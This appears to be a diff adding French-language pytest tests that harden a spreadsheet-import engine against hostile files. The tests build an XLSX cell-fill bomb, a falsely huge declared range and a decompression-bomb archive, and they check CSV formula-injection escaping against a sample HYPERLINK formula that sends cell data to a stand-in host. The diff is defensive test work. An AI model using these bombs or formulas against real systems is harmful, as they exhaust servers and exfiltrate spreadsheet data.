@@ -258,6 +258,84 @@ def test_xlsx_plusieurs_feuilles_demande_laquelle() -> None:
     assert bad.value.code == "example_xlsx"
 
 
+def _rewrite_sheet(raw: bytes, edit: Any, extra: dict[str, bytes] | None = None) -> bytes:
+    """Le classeur `raw` dont le XML de la première feuille passe par `edit`."""
+    import io
+    import zipfile
+
+    out = io.BytesIO()
+    with (
+        zipfile.ZipFile(io.BytesIO(raw)) as src,
+        zipfile.ZipFile(out, "w", zipfile.ZIP_DEFLATED) as dst,
+    ):
+        for info in src.infolist():
+            data = src.read(info)
+            if info.filename == "xl/worksheets/sheet1.xml":
+                data = edit(data)
+            dst.writestr(info.filename, data)
+        for name, data in (extra or {}).items():
+            dst.writestr(name, data)
+    return out.getvalue()
+
+
+def test_xlsx_bombe_de_cellules_refusee() -> None:
+    """Ticket 2efcb691 : une cellule en colonne XFD sur chaque ligne d'un petit fichier
+    ferait combler des milliards de cellules ; refus nommé une fois la borne passée."""
+    import re
+
+    rows = "".join(
+        f'<row r="{n}"><c r="XFD{n}" t="inlineStr"><is><t>x</t></is></c></row>'
+        for n in range(1, 400)
+    )
+
+    def bomb(xml: bytes) -> bytes:
+        return re.sub(
+            rb"<sheetData>.*</sheetData>|<sheetData/>",
+            f"<sheetData>{rows}</sheetData>".encode(),
+            xml,
+            flags=re.S,
+        )
+
+    raw = _rewrite_sheet(_xlsx({"Feuil1": [["a"]]}), bomb)
+    assert len(raw) < 20_000
+    with pytest.raises(ExampleError) as refused:
+        read_example(ImportDeclaration("x", "X", "xlsx"), raw)
+    assert refused.value.code == "example_xlsx_too_large"
+
+
+def test_xlsx_zone_declaree_immense_ignoree() -> None:
+    """Ticket 2efcb691 : une feuille de deux lignes qui déclare `A1:XFD1048576` n'est pas
+    comblée jusque-là : elle se lit comme ses vraies cellules."""
+    import re
+
+    def huge(xml: bytes) -> bytes:
+        return re.sub(rb'<dimension ref="[^"]*"/>', b'<dimension ref="A1:XFD1048576"/>', xml)
+
+    raw = _rewrite_sheet(_xlsx({"Feuil1": [["cle", "poids"], ["A", 1]]}), huge)
+    example = read_example(ImportDeclaration("x", "X", "xlsx"), raw)
+    assert example.columns == ["cle", "poids"]
+    assert [r.data for r in example.records] == [{"cle": "A", "poids": 1}]
+
+
+def test_xlsx_archive_trop_lourde_une_fois_decompressee(monkeypatch: pytest.MonkeyPatch) -> None:
+    """Ticket 2efcb691 : la taille décompressée de l'archive est bornée avant ouverture,
+    pour la lecture des feuilles comme pour celle des lignes."""
+    from ossie_studio.imports import engine
+
+    monkeypatch.setattr(engine, "XLSX_MAX_UNPACKED_BYTES", 1024 * 1024)
+    raw = _rewrite_sheet(
+        _xlsx({"Feuil1": [["a"], ["1"]]}), lambda xml: xml, {"xl/media/vide.bin": b"\0" * 2_000_000}
+    )
+    assert len(raw) < 100_000
+    for read in (
+        engine.sheet_names,
+        lambda r: read_example(ImportDeclaration("x", "X", "xlsx"), r),
+    ):
+        with pytest.raises(ExampleError) as refused:
+            read(raw)
+        assert refused.value.code == "example_xlsx_too_large"
+
+
 def test_colonnes_comparees_aux_proprietes() -> None:
     from ossie_studio.imports.columns import compare, infer_type, property_name
 
@@ -607,3 +685,38 @@ def test_xlsx_ligne_plus_longue_que_l_en_tete_rien_perdu() -> None:
 def test_en_tete_en_double_et_cellules_en_trop_deux_notes() -> None:
     example = read_example(DECL, b"a;a\n1;2;3\n")
     assert [n.payload()["code"] for n in example.notes] == ["header_renamed", "extra_cells"]
+
+
+def test_csv_des_erreurs_neutralise_les_formules() -> None:
+    """Ticket a76b22ef : une valeur importée qui commence par un caractère de formule sort
+    du CSV des erreurs écrite comme du texte (apostrophe) ; les autres sont inchangées."""
+    from ossie_studio.imports.engine import Example, Record, Transformed
+    from ossie_studio.imports.error_report import errors_csv
+
+    data = {
+        "cle": "=1+1",
+        "lien": '=HYPERLINK("https://example.com/?d="&A1;"Voir")',
+        "plus": "+1",
+        "moins": "-2",
+        "arobase": "@SUM(A1)",
+        "tab": "\tx",
+        "ordinaire": "Livre 1",
+        "egal": "a=b",
+    }
+    example = Example([Record(data, "ligne 2")], list(data))
+    done = Transformed([], errors=[{"where": "ligne 2", "message": "=cause", "field": ""}])
+    rows = list(
+        csv.reader(errors_csv(done, example).removeprefix("\ufeff").splitlines(), delimiter=";")
+    )
+    assert rows[1] == [
+        "2",
+        "'=cause",
+        "'=1+1",
+        '\'=HYPERLINK("https://example.com/?d="&A1;"Voir")',
+        "'+1",
+        "'-2",
+        "'@SUM(A1)",
+        "'\tx",
+        "Livre 1",
+        "a=b",
+    ]
